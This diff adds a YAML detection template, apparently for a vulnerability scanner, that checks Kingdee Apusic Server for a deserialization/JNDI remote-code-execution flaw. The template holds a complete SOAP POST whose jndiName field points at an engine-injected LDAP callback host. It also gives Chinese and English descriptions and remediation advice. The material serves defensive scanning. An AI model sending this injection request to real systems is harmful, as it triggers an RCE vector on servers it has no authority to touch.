@@ -1,0 +1,87 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-1921
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /ormrpc/services/ServiceFactoryService
+    Headers: |-
+      Cookie: EASSESSIONID=1991346249; NAPRoutID=1991346249
+      Content-Type: application/xml
+      Soapaction: something
+    PostData: |-
+      <?xml version="1.0" encoding="utf-8"?>
+      <soapenv:Envelope xmlns:soapenv="http://schemas.xmlsoap.org/soap/envelope/" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns:xsd="http://www.w3.org/2001/XMLSchema" xmlns:buil="http://build.antlr">
+      <soapenv:Header/>
+      <soapenv:Body>
+      <buil:getService soapenv:encodingStyle="http://schemas.xmlsoap.org/soap/encoding/">
+      <environment xmlns:apachesoap="http://xml.apache.org/xml-soap" xmlns:soapenc="http://schemas.xmlsoap.org/soap/encoding/" xsi:type="apachesoap:Map">
+      <item>
+      <key xsi:type="soapenc:string">jndiName</key>
+      <value xsi:type="soapenc:string">ldap://$oobDomain</value>
+      </item>
+      </environment>
+      </buil:getService>
+      </soapenv:Body>
+      </soapenv:Envelope>
+    AdditionalParams: ""
+    Remark: 探测请求：反序列化/JNDI 指向反连地址（$oobDomain 由引擎注入）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: oob
+    ResponseIndex: -1
+    Target: body
+    Condition: gt_baseline
+    Content: ""
+    Logic: ""
+    OobWaitMs: 8000
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: CWE-502
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - rce
+  - deserialization
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 金蝶天燕ApusicServer servicefactoryservice 远程命令执行漏洞
+    Description: |-
+      反序列化/JNDI 地址指向反连域名（$oobDomain 由引擎注入），反连平台按 token 命中即判定。
+      目标无法出网、JDK 受限或反连平台未配置时漏报（安全侧失败）。
+    Solution: 升级到官方修复版本；对相关接口增加鉴权与参数校验；命中后按漏洞类型处置。
+    AffectedProducts: header="Apusic"
+  en:
+    Name: ApusicServer Deserialization (OOB)
+    Description: |-
+      Deserialization/JNDI points at the OOB domain ($oobDomain injected by the engine); a token callback confirms it.
+      Misses without egress, on restricted JDKs, or when the OOB platform is not configured.
+    Solution: Upgrade to the official fixed version; add authentication and parameter validation; remediate by vulnerability type after a hit.
+    AffectedProducts: ApusicServer
+PocType: yaml
+AddTime: 2026-09-29T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
